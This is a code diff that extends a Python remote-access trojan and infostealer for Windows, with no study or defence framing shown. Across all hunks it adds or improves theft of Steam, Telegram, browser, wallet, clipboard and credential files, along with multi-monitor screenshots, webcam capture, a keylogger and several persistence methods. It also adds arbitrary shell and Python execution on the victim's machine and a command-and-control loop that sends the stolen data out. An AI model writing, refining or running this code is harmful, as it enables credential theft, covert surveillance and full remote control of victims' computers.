+                        if f.is_file():
+                            z.write(f, f.relative_to(tmp))
+                else:
+                    z.write(tmp, tmp.name)
             send_file(zp)
             zp.unlink(missing_ok=True)
             sh.rmtree(tmp, ignore_errors=True)
@@ -592,32 +781,41 @@ def steal_wallets():
     send("*Wallets exfil'd:* " + (", ".join(results) if results else "none"))
 
 def steal_steam():
-    steam_base = Path(os.getenv("LOCALAPPDATA")) / "Steam"
+    steam_base = None
+    # try registry first (most reliable)
+    try:
+        import winreg
+        for hive in (winreg.HKEY_LOCAL_MACHINE, winreg.HKEY_CURRENT_USER):
+            for sub in (r"SOFTWARE\WOW6432Node\Valve\Steam", r"SOFTWARE\Valve\Steam"):
+                try:
+                    k = winreg.OpenKey(hive, sub)
+                    path, _ = winreg.QueryValueEx(k, "InstallPath")
+                    steam_base = Path(path)
+                    break
+                except:
+                    pass
+            if steam_base:
+                break
+    except:
+        pass
+    if not steam_base:
+        steam_base = Path(os.getenv("LOCALAPPDATA", "")) / "Steam"
     if not steam_base.exists():
-        # try registry
-        try:
-            import winreg
-            k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
-                               r"SOFTWARE\WOW6432Node\Valve\Steam")
-            path, _ = winreg.QueryValueEx(k, "InstallPath")
-            steam_base = Path(path)
-        except:
-            send("*Steam:* not found")
-            return
-    ssfn_files = list(steam_base.glob("ssfn*"))
-    cfg_dir    = steam_base / "config"
-    out_files  = ssfn_files[:]
-    if (cfg_dir / "config.vdf").exists():
-        out_files.append(cfg_dir / "config.vdf")
-    if (cfg_dir / "loginusers.vdf").exists():
-        out_files.append(cfg_dir / "loginusers.vdf")
+        send("*Steam:* not found")
+        return
+    out_files = list(steam_base.glob("ssfn*"))
+    cfg = steam_base / "config"
+    for name in ("config.vdf", "loginusers.vdf", "SteamAppData.vdf"):
+        p = cfg / name
+        if p.exists():
+            out_files.append(p)
     for f in out_files:
         send_file(f)
     if not out_files:
         send("*Steam:* no session files")
 
 def steal_telegram():
-    tg_base = Path(os.getenv("APPDATA")) / "Telegram Desktop/tdata"
+    tg_base = Path(os.getenv("APPDATA", "")) / "Telegram Desktop/tdata"
     if not tg_base.exists():
         send("*Telegram:* tdata not found")
         return
@@ -657,40 +855,44 @@ def steal_wifi():
         pass
 
 def steal_files():
-    """Grab documents, keys, seed phrases from common locations."""
     import tempfile, shutil as sh
-    targets = []
     home    = Path.home()
     scan_roots = [
         home / "Desktop",
         home / "Documents",
         home / "Downloads",
+        home / "OneDrive",
+        home / "OneDrive/Documents",
     ]
     extensions = {
         ".txt", ".pdf", ".doc", ".docx", ".xls", ".xlsx",
         ".key", ".pem", ".ppk", ".ovpn", ".wallet", ".dat",
-        ".kdbx", ".psafe3",
+        ".kdbx", ".psafe3", ".json", ".csv", ".xml", ".env",
+        ".cfg", ".ini", ".conf",
     }
     keywords = {
         "seed", "wallet", "recovery", "mnemonic", "private",
         "password", "passwd", "secret", "backup", "2fa",
+        "credential", "api_key", "apikey", "token", "auth",
+        "login", "account", "access_key", "aws", "azure",
     }
+    targets = []
     for root in scan_roots:
         if not root.exists():
             continue
         for f in root.rglob("*"):
             if not f.is_file():
                 continue
-            if f.stat().st_size > 20 * 1024 * 1024:   # skip >20 MB
+            if f.stat().st_size > 20 * 1024 * 1024:
                 continue
             if f.suffix.lower() in extensions or any(kw in f.name.lower() for kw in keywords):
                 targets.append(f)
     if not targets:
-        send("*Files:* nothing interesting found")
+        send("*Files:* nothing found")
         return
     zp = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'files').hexdigest()[:8]}.zip"
     with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED) as z:
-        for f in targets[:200]:           # cap at 200 files
+        for f in targets[:200]:
             try:
                 z.write(f, f.name)
             except:
@@ -698,38 +900,86 @@ def steal_files():
     send_file(zp)
     zp.unlink(missing_ok=True)
 
+def steal_clipboard():
+    """Grab current clipboard content (text + image)."""
+    import tempfile
+    # text
+    try:
+        import ctypes
+        u32 = ctypes.windll.user32
+        k32_ = ctypes.windll.kernel32
+        u32.OpenClipboard(0)
+        # CF_UNICODETEXT = 13
+        h = u32.GetClipboardData(13)
+        if h:
+            ptr = k32_.GlobalLock(h)
+            if ptr:
+                text = ctypes.wstring_at(ptr)
+                k32_.GlobalUnlock(h)
+                if text.strip():
+                    send(f"*Clipboard text:*\n```\n{text[:3000]}\n```")
+        u32.CloseClipboard()
+    except:
+        pass
+    # image (CF_DIB = 8)
+    try:
+        mss = _import("mss")  # reuse mss for screen grab of clipboard via PIL
+        PIL_Image = _import("PIL.Image")
+        import io, tempfile as tf
+        # PIL clipboard grab
+        img = PIL_Image.grabclipboard()
+        if img:
+            out = Path(tf.mktemp(suffix=".png"))
+            img.save(out)
+            send_photo(out)
+            out.unlink(missing_ok=True)
+    except:
+        pass
+
 def screenshot():
     import tempfile
     mss = _import("mss")
-    out = Path(tempfile.mktemp(suffix=".png"))
+    # capture all monitors
     with mss.mss() as s:
-        s.shot(output=str(out))
-    send_photo(out)
-    out.unlink(missing_ok=True)
+        for i, mon in enumerate(s.monitors[1:], 1):
+            out = Path(tempfile.mktemp(suffix=".png"))
+            img = s.grab(mon)
+            mss.tools.to_png(img.rgb, img.size, output=str(out))
+            send_photo(out)
+            out.unlink(missing_ok=True)
 
 def webcam_snap():
     import tempfile
     cv2 = _import("cv2")
-    cap = cv2.VideoCapture(0)
-    ret, frame = cap.read()
-    cap.release()
-    if ret:
-        out = Path(tempfile.mktemp(suffix=".jpg"))
-        cv2.imwrite(str(out), frame)
-        send_photo(out)
-        out.unlink(missing_ok=True)
-    else:
-        send("*Webcam:* no device")
+    # try up to 3 devices
+    for idx in range(3):
+        cap = cv2.VideoCapture(idx)
+        if not cap.isOpened():
+            continue
+        # warm up — first frames are often dark
+        for _ in range(5):
+            cap.read()
+        ret, frame = cap.read()
+        cap.release()
+        if ret:
+            out = Path(tempfile.mktemp(suffix=".jpg"))
+            cv2.imwrite(str(out), frame)
+            send_photo(out)
+            out.unlink(missing_ok=True)
+            return
+    send("*Webcam:* no device found")
 
 def persist():
     import winreg
-    exe = sys.executable
+    exe     = sys.executable
     methods = []
-    # 1. HKCU Run key
+    # 1. HKCU Run
     try:
-        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
-                           r"Software\Microsoft\Windows\CurrentVersion\Run",
-                           0, winreg.KEY_SET_VALUE)
+        k = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_SET_VALUE,
+        )
         winreg.SetValueEx(k, "RuntimeBroker64", 0, winreg.REG_SZ, exe)
         winreg.CloseKey(k)
         methods.append("HKCU\\Run")
@@ -743,14 +993,26 @@ def persist():
         methods.append("Startup folder")
     except:
         pass
-    # 3. Scheduled task (no elevation needed for /sc onidle)
+    # 3. Scheduled task (onlogon, any user)
     try:
         subprocess.run(
-            ["schtasks", "/create", "/tn", "RuntimeBroker64",
-             "/tr", exe, "/sc", "onlogon", "/f"],
+            ["schtasks", "/create", "/tn", "RuntimeBroker64Update",
+             "/tr", exe, "/sc", "onlogon", "/rl", "highest", "/f"],
             capture_output=True, timeout=10,
         )
         methods.append("Scheduled task")
+    except:
+        pass
+    # 4. HKCU Explorer UserInitMprLogonScript (runs at logon as user, no UAC)
+    try:
+        k = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Environment",
+            0, winreg.KEY_SET_VALUE,
+        )
+        winreg.SetValueEx(k, "UserInitMprLogonScript", 0, winreg.REG_SZ, exe)
+        winreg.CloseKey(k)
+        methods.append("UserInitMprLogonScript")
     except:
         pass
     send(f"*Persist:* `{exe}`\nMethods: {', '.join(methods) if methods else 'none'}")
@@ -764,7 +1026,7 @@ def shell(cmd: str):
         )
         send(f"```\n{out_[:3800]}\n```")
     except subprocess.CalledProcessError as e:
-        send(f"```\n{e.output[:3800]}\n```")
+        send(f"```\n{(e.output or '')[:3800]}\n```")
     except Exception as e:
         send(f"*Error:* `{e}`")
 
@@ -777,11 +1039,26 @@ def dl_file(path: str):
 
 def ul_file(url: str, dest: str):
     try:
-        r = _session().get(url.strip(), timeout=30)
-        Path(dest.strip()).write_bytes(r.content)
-        send(f"*UL:* saved to `{dest}`")
+        r = _session().get(url.strip(), timeout=60, stream=True)
+        dst = Path(dest.strip())
+        dst.parent.mkdir(parents=True, exist_ok=True)
+        with open(dst, "wb") as f:
+            for chunk in r.iter_content(65536):
+                f.write(chunk)
+        send(f"*UL:* saved to `{dest}` ({dst.stat().st_size} bytes)")
     except Exception as e:
         send(f"*UL error:* `{e}`")
+
+def exec_py(code: str):
+    """Execute arbitrary Python in the victim's context and return stdout."""
+    import io, contextlib
+    buf = io.StringIO()
+    try:
+        with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
+            exec(code, {"__builtins__": __builtins__})   # noqa: S102
+    except Exception as e:
+        buf.write(f"\nException: {e}")
+    send(f"```\n{buf.getvalue()[:3800]}\n```")
 
 # ── keylogger ─────────────────────────────────────────────────────────────────
 
@@ -792,6 +1069,7 @@ _keylog_thread = None
 def keystart():
     global _keylog_active, _keylog_thread, _keylog_buf
     if _keylog_active:
+        send("*Keylogger:* already running")
         return
     keyboard = _import("keyboard")
     _keylog_active = True
@@ -818,11 +1096,21 @@ def keydump():
     out.unlink(missing_ok=True)
     _keylog_buf = []
 
+# ── helper: write text results to temp and send ───────────────────────────────
+
+def _send_text(results: list, tag: str, empty_msg: str):
+    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    sep = "\n\n" if tag in ("creds", "cc") else "\n"
+    out.write_text(sep.join(results) if results else empty_msg, encoding="utf-8")
+    send_file(out)
+    out.unlink(missing_ok=True)
+
 def steal_all():
     for fn in [
         sysinfo, steal_browsers, steal_cookies, steal_cc,
-        steal_history, steal_discord, steal_wallets, steal_steam,
-        steal_telegram, steal_wifi, steal_files, screenshot,
+        steal_autofill, steal_history, steal_discord, steal_wallets,
+        steal_extensions, steal_steam, steal_telegram, steal_wifi,
+        steal_files, steal_clipboard, screenshot,
     ]:
         try:
             fn()
@@ -832,6 +1120,8 @@ def steal_all():
 # ── C2 polling loop ───────────────────────────────────────────────────────────
 
 _last_update = 0
+_POLL_INTERVAL = 2      # seconds between polls
+_MAX_BACKOFF   = 60     # cap retry sleep
 
 def _get_updates():
     global _last_update
@@ -851,33 +1141,38 @@ def _get_updates():
     except:
         return []
 
+_DISPATCH = {
+    "/info":        sysinfo,
+    "/steal_all":   steal_all,
+    "/browsers":    steal_browsers,
+    "/cookies":     steal_cookies,
+    "/cc":          steal_cc,
+    "/autofill":    steal_autofill,
+    "/history":     steal_history,
+    "/discord":     steal_discord,
+    "/wallets":     steal_wallets,
+    "/extensions":  steal_extensions,
+    "/steam":       steal_steam,
+    "/telegram":    steal_telegram,
+    "/wifi":        steal_wifi,
+    "/files":       steal_files,
+    "/clipboard":   steal_clipboard,
+    "/screen":      screenshot,
+    "/webcam":      webcam_snap,
+    "/keystart":    keystart,
+    "/keydump":     keydump,
+    "/persist":     persist,
+}
+
 def _handle(text: str):
     text = text.strip()
-    dispatch = {
-        "/info":       sysinfo,
-        "/steal_all":  steal_all,
-        "/browsers":   steal_browsers,
-        "/cookies":    steal_cookies,
-        "/cc":         steal_cc,
-        "/history":    steal_history,
-        "/discord":    steal_discord,
-        "/wallets":    steal_wallets,
-        "/steam":      steal_steam,
-        "/telegram":   steal_telegram,
-        "/wifi":       steal_wifi,
-        "/files":      steal_files,
-        "/screen":     screenshot,
-        "/webcam":     webcam_snap,
-        "/keystart":   keystart,
-        "/keydump":    keydump,
-        "/persist":    persist,
-    }
-    for cmd, fn in dispatch.items():
-        if text == cmd:
-            threading.Thread(target=fn, daemon=True).start()
-            return
+    if text in _DISPATCH:
+        threading.Thread(target=_DISPATCH[text], daemon=True).start()
+        return
     if text.startswith("/sh "):
         threading.Thread(target=shell, args=(text[4:],), daemon=True).start()
+    elif text.startswith("/py "):
+        threading.Thread(target=exec_py, args=(text[4:],), daemon=True).start()
     elif text.startswith("/dl "):
         dl_file(text[4:])
     elif text.startswith("/ul "):
@@ -887,22 +1182,27 @@ def _handle(text: str):
         else:
             send("*Usage:* `/ul <url> <dest_path>`")
     elif text == "/help":
+        cmds = " ".join(sorted(_DISPATCH.keys()))
         send(
             "*Commands:*\n"
-            "/info /steal\\_all /browsers /cookies /cc /history\n"
-            "/discord /wallets /steam /telegram /wifi /files\n"
-            "/screen /webcam /keystart /keydump /persist\n"
-            "/sh `<cmd>` /dl `<path>` /ul `<url> <dest>`"
+            f"{cmds}\n\n"
+            "/sh `<cmd>` — shell\n"
+            "/py `<code>` — exec Python\n"
+            "/dl `<path>` — download file\n"
+            "/ul `<url> <dest>` — upload file to victim"
         )
 
 def c2_loop():
     send(
-        f"🟢 *Online* — `{socket.gethostname()}` `{os.getenv('USERNAME')}`\n"
+        f"🟢 *Online* — `{socket.gethostname()}` / `{os.getenv('USERNAME')}`\n"
         f"Send /help for command list."
     )
+    backoff = _POLL_INTERVAL
     while True:
         try:
-            for upd in _get_updates():
+            updates = _get_updates()
+            backoff = _POLL_INTERVAL   # reset on success
+            for upd in updates:
                 msg = upd.get("message") or upd.get("edited_message")
                 if not msg:
                     continue
@@ -910,8 +1210,8 @@ def c2_loop():
                 if txt:
                     threading.Thread(target=_handle, args=(txt,), daemon=True).start()
         except:
-            pass
-        time.sleep(2)
+            backoff = min(backoff * 2, _MAX_BACKOFF)
+        time.sleep(backoff + random.uniform(0, 1))
 
 def run():
     if _check_sandbox():
